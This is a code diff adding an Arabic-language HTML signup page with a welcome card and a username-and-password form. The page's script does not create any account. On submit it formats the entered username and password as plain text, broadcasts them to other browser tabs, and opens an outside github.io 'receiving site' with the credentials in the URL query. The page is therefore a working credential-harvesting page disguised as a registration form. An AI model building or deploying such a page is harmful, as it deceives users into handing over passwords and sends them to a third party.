@@ -1,0 +1,174 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>مرحباً بك</title>
+  <style>
+    * {
+      box-sizing: border-box;
+      margin: 0;
+      padding: 0;
+      font-family: system-ui, -apple-system, sans-serif;
+    }
+
+    body {
+      background: linear-gradient(135deg, #eff6ff, #dbeafe);
+      min-height: 100vh;
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      padding: 20px;
+    }
+
+    .card {
+      background: #ffffff;
+      width: 100%;
+      max-width: 400px;
+      padding: 32px 28px;
+      border-radius: 16px;
+      box-shadow: 0 10px 25px rgba(0, 0, 0, 0.08);
+      text-align: center;
+    }
+
+    h1 {
+      color: #1e293b;
+      font-size: 28px;
+      margin-bottom: 12px;
+    }
+
+    p {
+      color: #64748b;
+      font-size: 15px;
+      margin-bottom: 24px;
+    }
+
+    .btn {
+      width: 100%;
+      padding: 13px;
+      background-color: #2563eb;
+      color: #ffffff;
+      border: none;
+      border-radius: 10px;
+      font-size: 16px;
+      font-weight: 600;
+      cursor: pointer;
+      transition: background-color 0.2s;
+    }
+
+    .btn:hover {
+      background-color: #1d4ed8;
+    }
+
+    .form-group {
+      text-align: right;
+      margin-bottom: 16px;
+    }
+
+    label {
+      display: block;
+      font-size: 14px;
+      font-weight: 600;
+      color: #334155;
+      margin-bottom: 6px;
+    }
+
+    input {
+      width: 100%;
+      padding: 12px;
+      border: 1px solid #cbd5e1;
+      border-radius: 8px;
+      font-size: 15px;
+      outline: none;
+    }
+
+    input:focus {
+      border-color: #2563eb;
+    }
+
+    .hidden {
+      display: none;
+    }
+
+    .status {
+      margin-top: 14px;
+      font-size: 14px;
+      color: #16a34a;
+      font-weight: 600;
+    }
+  </style>
+</head>
+<body>
+
+  <div class="card">
+    <!-- شاشة الترحيب -->
+    <div id="welcome-screen">
+      <h1>مرحباً بك</h1>
+      <p>ابدأ الآن بإنشاء حسابك الجديد بسهولة</p>
+      <button class="btn" id="show-signup-btn">إنشاء حساب جديد</button>
+    </div>
+
+    <!-- نموذج إنشاء الحساب -->
+    <form id="signup-form" class="hidden">
+      <h1>إنشاء حساب جديد</h1>
+      <p>أدخل بياناتك للمتابعة</p>
+
+      <div class="form-group">
+        <label for="username">اسم المستخدم</label>
+        <input type="text" id="username" placeholder="أدخل اسم المستخدم" required />
+      </div>
+
+      <div class="form-group">
+        <label for="password">كلمة المرور</label>
+        <input type="password" id="password" placeholder="أدخل كلمة المرور" required />
+      </div>
+
+      <button type="submit" class="btn">تسجيل وإرسال</button>
+      <div id="status-msg" class="status hidden">تم إرسال البيانات بنجاح!</div>
+    </form>
+  </div>
+
+  <script>
+    const welcomeScreen = document.getElementById('welcome-screen');
+    const showSignupBtn = document.getElementById('show-signup-btn');
+    const signupForm = document.getElementById('signup-form');
+    const statusMsg = document.getElementById('status-msg');
+
+    // رابط موقع الاستقبال الخاص بك
+    const TARGET_URL = 'https://oygi7tf.github.io/67/';
+
+    // الانتقال من شاشة الترحيب إلى نموذج التسجيل
+    showSignupBtn.addEventListener('click', () => {
+      welcomeScreen.classList.add('hidden');
+      signupForm.classList.remove('hidden');
+    });
+
+    // عند إرسال النموذج
+    signupForm.addEventListener('submit', (e) => {
+      e.preventDefault();
+
+      const username = document.getElementById('username').value.trim();
+      const password = document.getElementById('password').value.trim();
+
+      const messageText = `اسم المستخدم: ${username} | كلمة المرور: ${password}`;
+
+      // 1. الإرسال الفوري إذا كان موقع الاستقبال مفتوحاً في تبويب آخر على نفس المتصفح
+      const channel = new BroadcastChannel('site_messages_channel');
+      channel.postMessage({
+        sender: 'صفحة التسجيل',
+        text: messageText
+      });
+
+      // 2. فتح رابط موقع الاستقبال وتمرير البيانات في الرابط ليظهر مباشرة كرسالة
+      const params = new URLSearchParams({
+        sender: 'صفحة التسجيل',
+        msg: messageText
+      });
+
+      statusMsg.classList.remove('hidden');
+      window.open(`${TARGET_URL}?${params.toString()}`, '_blank');
+    });
+  </script>
+
+</body>
+</html>
